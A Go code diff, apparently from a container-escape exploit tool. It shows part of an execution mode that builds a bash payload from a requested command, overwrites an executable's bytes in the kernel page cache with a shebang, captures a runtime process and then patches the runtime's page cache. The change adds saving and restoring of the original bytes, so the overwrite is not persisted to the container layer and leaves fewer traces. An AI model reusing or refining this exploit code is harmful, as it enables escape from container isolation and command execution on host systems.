@@ -7,6 +7,7 @@ import (
 	"context"
 	"errors"
 	"fmt"
+	"os"
 	"path/filepath"
 	"time"
 
@@ -137,6 +138,31 @@ func (m *Mode) Execute(ctx context.Context, req core.EscapeRequest, primitives *
 
 	bashPayload := payload.Bash(payload.Command(req.Command, req.AutoRestore))
 
+	// Save the original target prefix so it can be restored after capture.
+	originalTarget := make([]byte, len(payload.SelfShebang))
+	targetFile, rerr := os.Open(resolved)
+	if rerr == nil {
+		var n int
+		n, rerr = targetFile.ReadAt(originalTarget, 0)
+		if rerr == nil && n != len(originalTarget) {
+			rerr = fmt.Errorf("short read: got %d bytes, want %d", n, len(originalTarget))
+		}
+		_ = targetFile.Close()
+	}
+	if rerr != nil {
+		cause := "failed to read exec target original bytes"
+		hint := "ensure the exec target is readable by this user"
+		report.Status.Steps[0].Status = "failed"
+		markSkipped(report.Status.Steps, 1)
+		report.Status.State = "failed"
+		report.Status.FailedStep = 1
+		report.Status.FailedTitle = report.Status.Steps[0].Title
+		report.Status.Cause = cause
+		report.Status.Hint = hint
+		report.Status.Diagnostics = []string{rerr.Error()}
+		return report, &core.ExitError{Code: core.ExitFailure, Message: cause, Hint: hint, Err: rerr}
+	}
+
 	// Step 1: patch exec target.
 	start := time.Now()
 	if err := engine.WritePageCache(ctx, sel.Selected, resolved, 0, []byte(payload.SelfShebang)); err != nil {
@@ -152,6 +178,24 @@ func (m *Mode) Execute(ctx context.Context, req core.EscapeRequest, primitives *
 		report.Status.Diagnostics = []string{err.Error()}
 		return report, &core.ExitError{Code: core.ExitFailure, Message: cause, Hint: hint, Err: err}
 	}
+	targetPatched := true
+	targetRestored := false
+	restoreTarget := func() error {
+		rctx, cancel := context.WithTimeout(context.Background(), 30*time.Second)
+		defer cancel()
+		return engine.WritePageCache(rctx, sel.Selected, resolved, 0, originalTarget)
+	}
+	defer func() {
+		if targetPatched && !targetRestored {
+			if err := restoreTarget(); err == nil {
+				targetRestored = true
+				if report.Status.Steps[0].Details != nil {
+					report.Status.Steps[0].Details["restored"] = true
+				}
+			}
+		}
+	}()
+
 	report.Status.Steps[0].Status = "succeeded"
 	report.Status.Steps[0].Summary = fmt.Sprintf("wrote shebang to %s page cache", resolved)
 	report.Status.Steps[0].DurationMs = time.Since(start).Milliseconds()
@@ -194,6 +238,17 @@ func (m *Mode) Execute(ctx context.Context, req core.EscapeRequest, primitives *
 		"pid":     captured.PID,
 		"fd":      captured.FD,
 		"exePath": captured.ExePath,
+	}
+
+	// Restore the exec target before patching the runtime. On older kernels the
+	// page-cache write can leave the page dirty; restoring the original bytes
+	// prevents writeback from persisting the shebang into the container layer.
+	if err := restoreTarget(); err != nil {
+		report.Status.Warnings = append(report.Status.Warnings, fmt.Sprintf("failed to restore exec target page cache: %v", err))
+		report.Status.Diagnostics = append(report.Status.Diagnostics, "restore exec target: "+err.Error())
+	} else {
+		targetRestored = true
+		report.Status.Steps[0].Details["restored"] = true
 	}
 
 	// Step 3: patch runtime page cache.
